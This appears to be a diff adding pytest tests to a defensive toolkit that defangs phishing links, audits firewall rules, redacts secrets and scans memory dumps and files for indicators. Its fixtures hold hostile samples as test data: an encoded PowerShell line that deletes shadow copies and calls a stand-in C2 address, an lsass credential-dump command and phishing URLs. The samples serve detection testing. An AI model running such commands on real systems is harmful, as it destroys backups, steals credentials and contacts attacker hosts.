@@ -23,6 +23,9 @@ def test_phishing_link_defanger():
     assert "hxxps://" in res["records"][0]["defanged"]
     assert "utm_source" not in res["records"][0]["sanitized"]
 
+    phish_path = execute_phishing_link_defanger(input_url="https://login-verify.evil.example/login")
+    assert phish_path["records"][0]["is_suspicious"] is True
+
 
 def test_file_entropy_triage():
     with tempfile.NamedTemporaryFile(delete=False) as tf:
@@ -44,6 +47,9 @@ def test_password_entropy_auditor():
     assert res["status"] == "success"
     assert res["entropy_bits"] >= 50.0
     assert "rating" in res
+
+    with pytest.raises(ValueError):
+        execute_password_entropy_auditor(generate_length=3)
 
 
 def test_defender_posture_checker():
@@ -110,3 +116,246 @@ def test_firewall_rule_auditor():
     res = execute_firewall_rule_auditor()
     assert res["status"] == "success"
     assert "total_rules_audited" in res
+
+
+def test_phishing_defanger_modern_vectors_and_redaction():
+    # Path @ must NOT trigger userinfo false positive; netloc user:pass@ MUST trigger and redact
+    clean_social = execute_phishing_link_defanger(input_url="https://example.com/@abdelrahman/post")
+    assert clean_social["records"][0]["is_suspicious"] is False
+
+    # Modern vectors: shortener, open redirect, high-risk TLD, non-ASCII homograph, creds + public IP
+    mixed_text = (
+        "Click https://user:secret123@203.0.113.45:8443/login?redirect=https://evil.zip/p&utm_source=mail "
+        "or https://bit.ly/3xTest or https://exаmple.top/verify "
+        "and http://192.168.1.50/router or ms-msdt:/id"
+    )
+    res = execute_phishing_link_defanger(text_content=mixed_text)
+    assert res["status"] == "success"
+    assert res["processed_count"] == 5
+
+    ip_rec, short_rec, unicode_rec, priv_rec, msdt_rec = res["records"]
+    assert "[REDACTED-SECRET]" in ip_rec["defanged"]
+    assert "secret123" not in ip_rec["defanged"]
+    assert "secret123" not in ip_rec["original"]
+    assert "[REDACTED-IP]" in ip_rec["defanged"]
+    assert "203.0.113.45" not in ip_rec["sanitized"]
+    assert any("open-redirect" in i.lower() for i in ip_rec["phishing_indicators"])
+
+    assert any("shortener" in i.lower() for i in short_rec["phishing_indicators"])
+    assert any("non-ascii" in i.lower() for i in unicode_rec["phishing_indicators"])
+    assert any("high-risk" in i.lower() for i in unicode_rec["phishing_indicators"])
+    assert "192[.]168[.]1[.]50" in priv_rec["defanged"]
+    assert "[BLOCKED-SCHEME:ms-msdt]" in msdt_rec["defanged"]
+    assert msdt_rec["is_suspicious"] is True
+
+
+def test_firewall_auditor_severity_risky_ports_and_ip_redaction():
+    sample_rules = [
+        {
+            "Rule Name": "Wide Open Test",
+            "Direction": "In",
+            "Action": "Allow",
+            "Enabled": "Yes",
+            "LocalPort": "Any",
+            "RemoteIP": "Any",
+        },
+        {
+            "Rule Name": "SMB NetBIOS Range",
+            "Direction": "In",
+            "Action": "Allow",
+            "Enabled": "Yes",
+            "LocalPort": "135-139, 445",
+            "RemoteIP": "203.0.113.77",
+        },
+        {
+            "Rule Name": "Internal Admin Subnet",
+            "Direction": "In",
+            "Action": "Allow",
+            "Enabled": "Yes",
+            "LocalPort": "3389",
+            "RemoteIP": "10.20.0.0/16",
+        },
+    ]
+    res = execute_firewall_rule_auditor(rules_override=sample_rules)
+    assert res["rule_source"] == "custom_input"
+    assert res["highest_severity"] == "CRITICAL"
+    assert res["permissive_rules_flagged_count"] == 3
+    assert res["summary_by_severity"] == {"CRITICAL": 1, "HIGH": 2, "MEDIUM": 0}
+
+    smb_rule = res["permissive_rules"][1]
+    assert smb_rule["remote_ip"] == "[REDACTED-IP]"
+    assert any("445/SMB" in f for f in smb_rule["flags"])
+    assert res["permissive_rules"][2]["remote_ip"] == "10.20.0.0/16"
+
+
+def test_blue_team_privacy_ipv6_tokens_defender_honest_failure_and_phishing(monkeypatch):
+    from types import SimpleNamespace
+    from blue_team_defense.tools import defender_posture_checker as dpc
+    from blue_team_defense.tools._privacy import is_public_ip, sanitize_ioc_text
+
+    assert is_public_ip("2001:db8::1") is True
+    assert is_public_ip("::ffff:203.0.113.9") is True
+    assert is_public_ip("::1") is False
+    assert is_public_ip("::ffff:127.0.0.1") is False
+
+    raw = (
+        r"time=10:12:45 peer=[2001:db8::1]:443 mapped=::ffff:203.0.113.9 lo=::1 "
+        r"Bearer github_pat_1234567890abcdef1234 xoxb-1234567890-abcdef "
+        r"C:\Users\abdelrahman\ioc.txt C:\Users\Public\ok.txt"
+    )
+    cleaned = sanitize_ioc_text(raw)
+    assert "10:12:45" in cleaned
+    assert "::1" in cleaned
+    assert "2001:db8::1" not in cleaned
+    assert "203.0.113.9" not in cleaned
+    assert "github_pat_1234567890abcdef1234" not in cleaned
+    assert "xoxb-1234567890-abcdef" not in cleaned
+    assert r"C:\Users\[REDACTED-USER]\ioc.txt" in cleaned
+    assert r"C:\Users\Public\ok.txt" in cleaned
+    assert sanitize_ioc_text(cleaned) == cleaned
+
+    app_phish = execute_phishing_link_defanger(input_url="ms-appinstaller:?source=https://evil.com")
+    assert app_phish["records"][0]["is_suspicious"] is True
+
+    # Honest failure guard: PowerShell/netsh unavailable or one profile OFF must NEVER fake SECURE 100/100
+    monkeypatch.setattr(dpc.subprocess, "run", lambda *a, **kw: (_ for _ in ()).throw(OSError("blocked")))
+    monkeypatch.setattr(dpc.platform, "system", lambda: "Windows")
+    unavail = execute_defender_posture_checker()
+    assert unavail["overall_posture_score"] == 0
+    assert unavail["posture_grade"] == "UNAVAILABLE"
+    assert unavail["defender"]["status"] == "unavailable"
+
+    def fake_mixed_firewall(*args, **kwargs):
+        cmd = args[0]
+        if cmd[0] == "netsh":
+            return SimpleNamespace(returncode=0, stdout="Domain State ON\nPublic State OFF\n")
+        return SimpleNamespace(returncode=1, stdout="")
+
+    monkeypatch.setattr(dpc.subprocess, "run", fake_mixed_firewall)
+    degraded = execute_defender_posture_checker()
+    assert degraded["firewall"]["firewall_active"] is False
+    assert degraded["firewall"]["status"] == "degraded"
+    assert degraded["posture_grade"] == "AT_RISK"
+
+
+def test_memory_yara_firewall_ipv6_wildcard_and_forward_slash_privacy(tmp_path):
+    import base64
+    from blue_team_defense.tools._privacy import sanitize_ioc_text
+    from blue_team_defense.tools.memory_dump_string_extractor import execute_memory_dump_string_extractor
+    from blue_team_defense.tools.yara_rule_scanner import execute_yara_rule_scanner
+
+    fwd = "Token myTok99 x-api-key=secret-42 C:/Users/abdelrahman/mem.dmp C:/Users/Public/ok.txt"
+    scrubbed = sanitize_ioc_text(fwd)
+    assert sanitize_ioc_text(scrubbed) == scrubbed
+    assert "myTok99" not in scrubbed
+    assert "secret-42" not in scrubbed
+    assert "abdelrahman" not in scrubbed
+    assert "C:/Users/[REDACTED-USER]/mem.dmp" in scrubbed
+    assert "C:/Users/Public/ok.txt" in scrubbed
+
+    ps_script = "vssadmin delete shadows /all; Invoke-RestMethod http://198.51.100.88/c2"
+    b64 = base64.b64encode(ps_script.encode("utf-16-le")).decode("ascii")
+    dump_file = tmp_path / "proc.dmp"
+    dump_file.write_bytes(
+        b"MZ"
+        + f"powershell -Enc {b64}\x00http://198.51.100.88/beacon\x00198.51.100.88\x00".encode("ascii")
+        + b"\x00vssadmin.exe delete shadows /all\x00sk-proj-TestSecretKey1234567890abcd\x00"
+    )
+    mem_res = execute_memory_dump_string_extractor(str(dump_file))
+    assert mem_res["status"] == "success"
+    assert "[REDACTED-IP]" in mem_res["indicators"]["ips_found"]
+    assert all("198.51.100.88" not in ip for ip in mem_res["indicators"]["ips_found"])
+    assert all("198.51.100.88" not in u for u in mem_res["indicators"]["urls_found"])
+    decoded = mem_res["indicators"]["decoded_ps_commands"]
+    assert decoded and "vssadmin delete shadows" in decoded[0]
+    assert "[REDACTED-IP]" in decoded[0] and "198.51.100.88" not in decoded[0]
+
+    yara_res = execute_yara_rule_scanner(str(tmp_path))
+    assert yara_res["flagged_files_count"] == 1
+    match_ids = {m["signature_id"]: m for m in yara_res["flagged_files"][0]["matches"]}
+    assert "SUSP_DEFENDER_SHADOW_TAMPER" in match_ids
+    assert "SUSP_EXPOSED_API_SECRET" in match_ids
+    assert match_ids["SUSP_EXPOSED_API_SECRET"]["snippet"] == "[REDACTED-SECRET]"
+
+    fw_v6 = execute_firewall_rule_auditor(
+        rules_override=[
+            {
+                "Rule Name": "Open IPv6 Exposed C:/Users/abdelrahman/srv.exe",
+                "Direction": "In",
+                "Action": "Allow",
+                "Enabled": "Yes",
+                "LocalPort": "Any",
+                "RemoteIP": "::/0",
+            }
+        ]
+    )
+    assert fw_v6["highest_severity"] == "CRITICAL"
+    assert "abdelrahman" not in fw_v6["permissive_rules"][0]["rule_name"]
+
+
+def test_privacy_proxy_auth_quoted_kv_and_prose_preservation():
+    from blue_team_defense.tools._privacy import sanitize_ioc_text
+
+    sample = (
+        "Proxy-Authorization: Basic dXNlcjpwYXNz "
+        "X-Api-Key: header_secret_88 "
+        "password=\"qSecret#9\" client_secret='cSecret' "
+        "Basic docs and Token_name stay untouched"
+    )
+    once = sanitize_ioc_text(sample)
+    assert sanitize_ioc_text(once) == once
+    assert "dXNlcjpwYXNz" not in once
+    assert "header_secret_88" not in once
+    assert "qSecret#9" not in once
+    assert "cSecret" not in once
+    assert "Basic docs" in once
+    assert "Token_name" in once
+
+
+def test_usb_honest_forensics_firewall_multitoken_and_yara_lsass_rules(tmp_path):
+    from blue_team_defense.tools.yara_rule_scanner import execute_yara_rule_scanner
+
+    usb_skipped = execute_usb_storage_forensics(scan_registry=False)
+    assert usb_skipped["data_source"] == "skipped"
+    assert usb_skipped["devices_found_count"] == 0
+    assert usb_skipped["usb_devices"] == []
+
+    usb_demo = execute_usb_storage_forensics(scan_registry=False, include_sample_fallback=True)
+    assert usb_demo["data_source"] == "sample_fallback"
+    assert usb_demo["devices_found_count"] == 2
+
+    fw_multi = execute_firewall_rule_auditor(
+        rules_override=[
+            {
+                "Rule Name": "Comma Listed Ingress",
+                "Direction": "In",
+                "Action": "Allow",
+                "Enabled": "Yes",
+                "LocalPort": "80, Any",
+                "RemoteIP": "10.0.0.5, 0.0.0.0/0",
+            }
+        ]
+    )
+    assert fw_multi["highest_severity"] == "CRITICAL"
+    assert fw_multi["permissive_rules_flagged_count"] == 1
+
+    pe_only = tmp_path / "benign.exe"
+    pe_only.write_bytes(b"MZ" + b"\x00" * 64)
+    lsass_bat = tmp_path / "dump.bat"
+    lsass_bat.write_text("procdump.exe -ma lsass.exe lsass.dmp\r\n", encoding="utf-8")
+
+    no_info = execute_yara_rule_scanner(
+        str(tmp_path),
+        signatures=None,
+        include_info=False,
+    )
+    assert no_info["highest_severity"] == "CRITICAL"
+    assert no_info["flagged_files_count"] == 1
+    assert no_info["flagged_files"][0]["matches"][0]["signature_id"] == "SUSP_LSASS_CREDENTIAL_DUMP"
+
+    bad_custom = [{"id": "BAD_REGEX", "name": "Broken", "type": "regex", "pattern": "[unclosed", "severity": "LOW"}]
+    safe_res = execute_yara_rule_scanner(str(tmp_path), signatures=bad_custom)
+    assert safe_res["status"] == "success"
+    assert safe_res["flagged_files_count"] == 0
+
+
